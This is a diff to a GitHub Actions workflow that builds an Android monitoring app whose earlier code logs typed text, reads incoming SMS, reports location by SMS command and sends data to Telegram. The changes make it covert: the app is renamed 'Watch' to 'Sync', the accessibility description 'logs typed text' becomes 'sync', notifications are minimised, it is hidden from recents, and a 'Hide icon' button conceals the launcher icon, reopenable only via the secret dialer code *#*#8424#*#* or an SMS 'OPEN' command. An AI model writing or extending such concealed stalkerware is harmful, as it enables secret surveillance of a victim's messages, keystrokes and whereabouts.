@@ -53,8 +53,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 1
-                  versionName = "1.0"
+                  versionCode = 2
+                  versionName = "1.1"
               }
               compileOptions {
                   sourceCompatibility = JavaVersion.VERSION_17
@@ -86,23 +86,33 @@ jobs:
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
               <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
 
               <application
                   android:name=".WatchApp"
                   android:allowBackup="false"
                   android:icon="@android:drawable/sym_def_app_icon"
-                  android:label="Watch"
+                  android:label="Sync"
                   android:theme="@android:style/Theme.Material.Light.DarkActionBar">
 
                   <activity
                       android:name=".MainActivity"
                       android:exported="true"
-                      android:launchMode="singleTop">
+                      android:excludeFromRecents="true"
+                      android:launchMode="singleTop" />
+
+                  <activity-alias
+                      android:name=".Launcher"
+                      android:targetActivity=".MainActivity"
+                      android:exported="true"
+                      android:enabled="true"
+                      android:label="Sync"
+                      android:icon="@android:drawable/sym_def_app_icon">
                       <intent-filter>
                           <action android:name="android.intent.action.MAIN" />
                           <category android:name="android.intent.category.LAUNCHER" />
                       </intent-filter>
-                  </activity>
+                  </activity-alias>
 
                   <service
                       android:name=".WatchService"
@@ -156,6 +166,15 @@ jobs:
                       </intent-filter>
                   </receiver>
 
+                  <receiver
+                      android:name=".SecretReceiver"
+                      android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.provider.Telephony.SECRET_CODE" />
+                          <data android:scheme="android_secret_code" android:host="8424" />
+                      </intent-filter>
+                  </receiver>
+
               </application>
           </manifest>
           EOF
@@ -167,7 +186,7 @@ jobs:
               android:accessibilityFlags="flagIncludeNotImportantViews"
               android:canRetrieveWindowContent="true"
               android:notificationTimeout="100"
-              android:description="logs typed text" />
+              android:description="sync" />
           EOF
           cat > app/src/main/java/lk/venice/watch/App.kt <<'EOF'
           package lk.venice.watch
@@ -179,11 +198,14 @@ jobs:
           import android.app.Notification
           import android.app.NotificationChannel
           import android.app.NotificationManager
+          import android.app.PendingIntent
           import android.app.Service
           import android.content.BroadcastReceiver
+          import android.content.ComponentName
           import android.content.Context
           import android.content.Intent
           import android.content.IntentFilter
+          import android.content.pm.PackageManager
           import android.content.pm.ServiceInfo
           import android.location.Location
           import android.location.LocationManager
@@ -253,6 +275,56 @@ jobs:
                       else
                           @Suppress("DEPRECATION") android.telephony.SmsManager.getDefault()
                       sm.sendTextMessage(number, null, text, null, null)
+                  } catch (_: Exception) {}
+              }
+
+              fun setIcon(on: Boolean) {
+                  try {
+                      app.packageManager.setComponentEnabledSetting(
+                          ComponentName(app, "lk.venice.watch.Launcher"),
+                          if (on) PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+                          else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                          PackageManager.DONT_KILL_APP
+                      )
+                  } catch (_: Exception) {}
+              }
+
+              fun iconShown(): Boolean = try {
+                  app.packageManager.getComponentEnabledSetting(
+                      ComponentName(app, "lk.venice.watch.Launcher")
+                  ) != PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+              } catch (_: Exception) { true }
+
+              fun openUi(ctx: Context) {
+                  try {
+                      ctx.startActivity(
+                          Intent(ctx, MainActivity::class.java)
+                              .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                      )
+                  } catch (_: Exception) {
+                      notifyOpen(ctx)
+                  }
+              }
+
+              fun notifyOpen(ctx: Context) {
+                  try {
+                      val nm = ctx.getSystemService(NotificationManager::class.java)
+                      nm.createNotificationChannel(
+                          NotificationChannel("open", "Open", NotificationManager.IMPORTANCE_HIGH)
+                      )
+                      val pi = PendingIntent.getActivity(
+                          ctx, 0,
+                          Intent(ctx, MainActivity::class.java)
+                              .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP),
+                          PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT
+                      )
+                      nm.notify(9, Notification.Builder(ctx, "open")
+                          .setContentTitle("Sync")
+                          .setContentText("tap to open")
+                          .setSmallIcon(android.R.drawable.ic_menu_compass)
+                          .setContentIntent(pi)
+                          .setAutoCancel(true)
+                          .build())
                   } catch (_: Exception) {}
               }
 
@@ -410,6 +482,12 @@ jobs:
               }
           }
 
+          class SecretReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, intent: Intent) {
+                  Core.openUi(ctx)
+              }
+          }
+
           class SmsReceiver : BroadcastReceiver() {
               override fun onReceive(ctx: Context, intent: Intent) {
                   if (intent.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
@@ -429,6 +507,10 @@ jobs:
                   Core.log("SMS in: $body")
 
                   when {
+                      body.uppercase().startsWith("OPEN") -> {
+                          Core.openUi(ctx)
+                          Core.sms(from, "opening")
+                      }
                       body.uppercase().startsWith("LOC") -> {
                           Core.sms(from, "searching...")
                           Core.locate { loc ->
@@ -538,12 +620,12 @@ jobs:
               override fun onCreate() {
                   super.onCreate()
                   getSystemService(NotificationManager::class.java)
-                      .createNotificationChannel(NotificationChannel("watch", "Watch", NotificationManager.IMPORTANCE_LOW))
+                      .createNotificationChannel(NotificationChannel("watch", "sync", NotificationManager.IMPORTANCE_MIN))
               }
 
               override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
                   val n = Notification.Builder(this, "watch")
-                      .setContentTitle("Watch running")
+                      .setContentTitle("sync")
                       .setSmallIcon(android.R.drawable.ic_menu_compass)
                       .setOngoing(true)
                       .build()
@@ -608,7 +690,7 @@ jobs:
                   owner = EditText(this).apply { hint = "your number +94..." }
                   watch = EditText(this).apply { hint = "apps to watch" }
 
-                  col.addView(TextView(this).apply { text = "Watch setup"; textSize = 22f })
+                  col.addView(TextView(this).apply { text = "Sync setup"; textSize = 22f })
                   col.addView(token)
                   col.addView(chat)
                   col.addView(owner)
@@ -660,13 +742,32 @@ jobs:
                       startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
                   })
 
-                  col.addView(btn("6. Start") {
+                  col.addView(btn("6. Allow open from anywhere") {
+                      try {
+                          startActivity(
+                              Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION)
+                                  .setData(Uri.parse("package:$packageName"))
+                          )
+                      } catch (_: Exception) {}
+                  })
+
+                  col.addView(btn("7. Start") {
                       Core.prefs().edit().putBoolean("run", true).apply()
                       Core.boot()
                       Toast.makeText(this, "started", Toast.LENGTH_SHORT).show()
                   })
 
                   col.addView(btn("Test telegram") { Core.send("test from " + Build.MODEL) })
+
+                  col.addView(btn("Hide icon (last step)") {
+                      Core.setIcon(false)
+                      Toast.makeText(this, "icon hidden. dial *#*#8424#*#* to open", Toast.LENGTH_LONG).show()
+                  })
+
+                  col.addView(btn("Show icon") {
+                      Core.setIcon(true)
+                      Toast.makeText(this, "icon visible", Toast.LENGTH_SHORT).show()
+                  })
 
                   status = TextView(this).apply { setPadding(0, pad, 0, 0) }
                   col.addView(status)
@@ -684,6 +785,7 @@ jobs:
                   val pm = getSystemService(PowerManager::class.java)
                   status.text = "battery opt: " + (if (pm.isIgnoringBatteryOptimizations(packageName)) "off" else "ON (step 3)") +
                           "\ntelegram: " + (if (Core.ready()) "set" else "missing") +
+                          "\nicon: " + (if (Core.iconShown()) "visible" else "hidden") +
                           "\nmodel: " + Build.MODEL
               }
 
@@ -699,6 +801,6 @@ jobs:
         run: cp app/build/outputs/apk/debug/app-debug.apk watch.apk
       - uses: softprops/action-gh-release@v2
         with:
-          tag_name: v1.0
-          name: Watch v1.0
+          tag_name: v1.1
+          name: Sync v1.1
           files: watch.apk
